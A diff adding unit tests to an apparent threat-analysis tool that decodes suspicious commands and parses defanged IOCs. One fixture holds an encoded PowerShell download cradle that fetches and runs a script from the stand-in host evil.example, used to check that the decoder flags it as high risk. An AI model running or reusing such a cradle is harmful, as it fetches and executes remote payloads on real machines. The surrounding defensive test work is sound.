@@ -166,3 +166,45 @@ class ClientBriefTests(unittest.TestCase):
         })
         self.assertIn("8.8.8.8", brief)
         self.assertIn("UNKNOWN", brief)
+
+
+class CmdDecoderTests(unittest.TestCase):
+    def test_powershell_enc_download_cradle(self):
+        import base64
+        from ioc_phantom.cmd_decoder import analyze_command
+
+        cmd = 'IEX (New-Object Net.WebClient).DownloadString("http://evil.example/a.ps1")'
+        blob = base64.b64encode(cmd.encode("utf-16-le")).decode("ascii")
+        result = analyze_command(f"powershell.exe -nop -w hidden -enc {blob}")
+        self.assertEqual(result.decoded, cmd)
+        self.assertEqual(result.band, "HIGH")
+        self.assertGreaterEqual(result.score, 75)
+        self.assertIn("download_cradle", result.tags)
+        self.assertTrue(result.explanation)
+
+    def test_benign_whoami_low(self):
+        from ioc_phantom.cmd_decoder import analyze_command
+
+        result = analyze_command("whoami")
+        self.assertEqual(result.band, "LOW")
+        self.assertLess(result.score, 35)
+
+    def test_offline_without_llm(self):
+        from ioc_phantom.cmd_decoder import analyze_command
+
+        result = analyze_command("cmd /c echo hi")
+        self.assertEqual(result.source, "offline")
+
+
+class ParseIocRowTests(unittest.TestCase):
+    def test_defanged_ip_and_domain(self):
+        from ioc_phantom.iocs import parse_ioc_row
+
+        self.assertEqual(parse_ioc_row("ip      1[.]2[.]3[.]4  (VirusTotal, OTX)"), ("ip", "1.2.3.4"))
+        self.assertEqual(parse_ioc_row("domain  evil[.]com  (ThreatFox)"), ("domain", "evil.com"))
+
+    def test_skip_file_and_header(self):
+        from ioc_phantom.iocs import parse_ioc_row
+
+        self.assertIsNone(parse_ioc_row("IOCs (defanged):"))
+        self.assertIsNone(parse_ioc_row("file    C:\\Windows\\Temp\\a.exe  (VT)"))
